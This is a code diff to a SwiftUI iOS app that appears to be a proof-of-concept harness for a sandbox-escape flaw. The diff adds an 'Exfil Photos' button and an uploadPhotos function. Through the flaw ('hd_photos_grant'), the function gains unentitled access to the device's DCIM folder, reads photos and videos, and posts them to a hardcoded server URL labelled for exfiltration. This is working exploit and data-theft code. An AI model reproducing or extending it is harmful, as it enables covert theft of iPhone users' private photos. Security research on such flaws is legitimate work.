@@ -6,6 +6,10 @@
 //
 
 import SwiftUI
+import Photos
+
+/// Server configuration for exfiltration
+let SERVER_URL = "http://192.168.100.10:8888/upload"
 
 /// Captures the shim's logger block into an observable string for the UI.
 final class Console: ObservableObject {
@@ -54,6 +58,10 @@ struct ContentView: View {
 
                 Section("Identity") {
                     Button("Show app identity (unentitled)") { showIdentity() }
+                }
+
+                Section("Exfil Photos") {
+                    Button("Upload Photos to Server") { uploadPhotos() }
                 }
 
                 Section("Log") {
@@ -108,6 +116,96 @@ struct ContentView: View {
     func showIdentity() {
         let r = asDict(hd_identity())
         console.append("identity: bundle=\(r["bundleID"] ?? "?") os=\(r["os"] ?? "?") build=\(r["build"] ?? "?") uid=\(r["uid"] ?? "?")")
+    }
+
+    func uploadPhotos() {
+        if !connected { connect() }
+        
+        // 通过漏洞获取 Media 目录访问权限
+        let grant = asDict(hd_photos_grant("/private/var/mobile/Media/DCIM"))
+        guard grant.bool("ok") else {
+            console.append("[upload] Failed to reach DCIM: \(grant["error"] ?? "unknown")")
+            return
+        }
+        console.append("[upload] Got access to DCIM")
+        
+        // 列出 DCIM 下的文件夹
+        let dcimPath = "/private/var/mobile/Media/DCIM"
+        let dcimList = asDict(hd_list(dcimPath))
+        let folders = dcimList["entries"] as? [[AnyHashable: Any]] ?? []
+        
+        console.append("[upload] Found \(folders.count) folders in DCIM")
+        
+        var uploadedCount = 0
+        let maxUploads = 10 // 限制上传数量用于测试
+        
+        for folder in folders where folder.bool("isDir") {
+            let folderName = folder.str("name")
+            if !folderName.contains("APPLE") { continue }
+            
+            let folderPath = dcimPath + "/" + folderName
+            let _ = asDict(hd_photos_grant(folderPath)) // 获取子文件夹权限
+            
+            let files = asDict(hd_list(folderPath))
+            let entries = files["entries"] as? [[AnyHashable: Any]] ?? []
+            
+            for entry in entries where !entry.bool("isDir") {
+                let fileName = entry.str("name")
+                let filePath = folderPath + "/" + fileName
+                
+                // 只上传图片
+                let ext = (fileName as NSString).pathExtension.lowercased()
+                guard ["jpg", "jpeg", "png", "heic", "mov", "mp4"].contains(ext) else { continue }
+                
+                // 读取文件
+                let readResult = asDict(hd_read(filePath, 0, 10 * 1024 * 1024)) // 最大10MB
+                guard readResult.bool("ok"), let data = readResult["data"] as? Data else {
+                    console.append("[upload] Failed to read \(fileName)")
+                    continue
+                }
+                
+                // 上传到服务器
+                uploadFile(data: data, fileName: fileName)
+                uploadedCount += 1
+                console.append("[upload] Sent \(fileName) (\(data.count) bytes)")
+                
+                if uploadedCount >= maxUploads {
+                    console.append("[upload] Reached max uploads limit (\(maxUploads))")
+                    return
+                }
+            }
+        }
+        
+        console.append("[upload] Done! Uploaded \(uploadedCount) files")
+    }
+    
+    func uploadFile(data: Data, fileName: String) {
+        guard let url = URL(string: SERVER_URL) else { return }
+        
+        var request = URLRequest(url: url)
+        request.httpMethod = "POST"
+        
+        let boundary = UUID().uuidString
+        request.setValue("multipart/form-data; boundary=\(boundary)", forHTTPHeaderField: "Content-Type")
+        
+        var body = Data()
+        body.append("--\(boundary)\r\n".data(using: .utf8)!)
+        body.append("Content-Disposition: form-data; name=\"file\"; filename=\"\(fileName)\"\r\n".data(using: .utf8)!)
+        body.append("Content-Type: application/octet-stream\r\n\r\n".data(using: .utf8)!)
+        body.append(data)
+        body.append("\r\n--\(boundary)--\r\n".data(using: .utf8)!)
+        
+        request.httpBody = body
+        
+        URLSession.shared.dataTask(with: request) { _, response, error in
+            DispatchQueue.main.async {
+                if let error = error {
+                    self.console.append("[upload] Error: \(error.localizedDescription)")
+                } else if let http = response as? HTTPURLResponse {
+                    self.console.append("[upload] Server responded: \(http.statusCode)")
+                }
+            }
+        }.resume()
     }
 
     /// Prove the reach: resolve the path, then list it, read one file, and show the
